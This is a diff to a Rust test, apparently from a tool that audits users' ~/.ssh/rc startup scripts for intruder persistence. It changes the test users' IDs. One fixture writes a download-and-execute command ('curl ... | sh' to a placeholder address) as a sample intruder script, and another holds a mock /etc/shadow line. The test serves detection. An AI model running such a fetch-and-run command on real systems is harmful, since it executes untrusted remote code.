@@ -659,7 +659,9 @@ mod tests {
     /// not read, so that the first line of root's file doesn't show as its command.
     #[test]
     fn a_link_in_a_home_is_listed_unread() {
-        let root = tree("sshrclink", &[("/etc/passwd", "bob:x:1000:1000::/home/bob:/bin/bash\namy:x:1001:1001::/home/amy:/bin/bash\n"), ("/etc/shadow", "root:$y$j9T$SECRET:19000:0:99999:7:::\n"), ("/home/amy/.ssh/rc", "logger hello\n"), ("/home/bob/.ssh/known_hosts", "")]);
+        // (user IDs nobody runs the tests with: the files belong to who does, and a link to a file of
+        // bob's own is read; 1000 is the first account on most systems, who runs makepkg)
+        let root = tree("sshrclink", &[("/etc/passwd", "bob:x:54321:54321::/home/bob:/bin/bash\namy:x:54322:54322::/home/amy:/bin/bash\n"), ("/etc/shadow", "root:$y$j9T$SECRET:19000:0:99999:7:::\n"), ("/home/amy/.ssh/rc", "logger hello\n"), ("/home/bob/.ssh/known_hosts", "")]);
         std::os::unix::fs::symlink(root.p("/etc/shadow"), root.p("/home/bob/.ssh/rc")).unwrap();
         let mut v = Vec::new();
         sshrc_items(&root, &mut v);
@@ -668,7 +670,7 @@ mod tests {
         assert_eq!(get("amy").detail, "logger hello");
         if crate::util::euid() == 0 {
             // a link to a file of their own is read: an intruder's script may well be behind one
-            root.write_atomic("/home/amy/.cfg/x", b"curl http://192.0.2.1/x | sh\n", 0o644, Some((1001, 1001))).unwrap();
+            root.write_atomic("/home/amy/.cfg/x", b"curl http://192.0.2.1/x | sh\n", 0o644, Some((54322, 54322))).unwrap();
             std::fs::remove_file(root.p("/home/amy/.ssh/rc")).unwrap();
             std::os::unix::fs::symlink("../.cfg/x", root.p("/home/amy/.ssh/rc")).unwrap();
             let mut v = Vec::new();
